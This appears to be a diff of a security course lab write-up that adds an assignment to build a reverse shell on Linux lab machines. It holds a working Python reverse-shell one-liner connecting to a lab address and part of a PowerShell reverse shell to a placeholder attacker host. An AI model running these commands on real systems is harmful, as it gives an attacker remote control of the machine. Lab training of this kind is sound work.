@@ -34,4 +34,6 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',AT
 ![image](https://user-images.githubusercontent.com/70865313/236590765-2f832798-ca29-46d8-929f-9e1acbf02f8b.png)
 
 
+Deliverable 4.  Hit the internet, see if you can create a python2,3 or php reverse shell on any of the linux targets.  Provide a screenshot similar to the one below as well as the full text of the command used and the results of the id command invoked on the rocky through the reverse shell.
+
 python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.39",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
